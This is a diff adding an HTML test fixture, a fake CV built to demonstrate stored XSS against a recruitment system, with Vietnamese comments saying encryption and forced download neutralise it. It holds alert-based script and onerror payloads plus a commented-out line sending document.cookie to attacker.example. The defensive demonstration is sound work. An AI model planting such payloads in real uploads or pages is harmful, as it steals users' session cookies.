@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<!--
+  CV "DOC" #1 - XSS trong NOI DUNG file.
+  Muc dich demo: mot ke tan cong nop mot "CV" that ra la trang HTML co
+  nhung ma JavaScript doc hai. Neu he thong tuyen dung nao do NGAY THO
+  render truc tiep file CV len trinh duyet nha tuyen dung, doan script
+  duoi day se chay (danh cap cookie/token).
+
+  He thong cua nhom PHONG THU nhu the nao:
+   - File CV duoc ma hoa AES-256-GCM ngay khi nhan -> tren dia chi la
+     ciphertext, khong con la HTML.
+   - Khi nha tuyen dung tai ve, server tra Content-Type: application/
+     octet-stream + Content-Disposition: attachment -> trinh duyet TAI
+     XUONG chu khong RENDER -> script khong bao gio chay.
+   => Noi dung doc hai bi "trung hoa" nho ma hoa + tai ve dang nhi phan.
+-->
+<html>
+<head><title>CV - "Hacker" Nguyen</title></head>
+<body>
+  <h1>Curriculum Vitae</h1>
+  <p>Ho ten: Nguyen Van H</p>
+
+  <!-- Payload XSS kinh dien (VO HAI o dang van ban, chi de minh hoa) -->
+  <script>
+    // Kich ban tan cong gia dinh: gui token cua nha tuyen dung ra ngoai.
+    // Trong demo, day chi la chuoi van ban nam trong ciphertext.
+    document.title = 'XSS!';
+    alert('Neu ban thay hop thoai nay khi XEM CV -> he thong da bi XSS!');
+    // new Image().src = 'http://attacker.example/steal?c=' + document.cookie;
+  </script>
+
+  <img src="x" onerror="alert('XSS qua thuoc tinh onerror')">
+</body>
+</html>
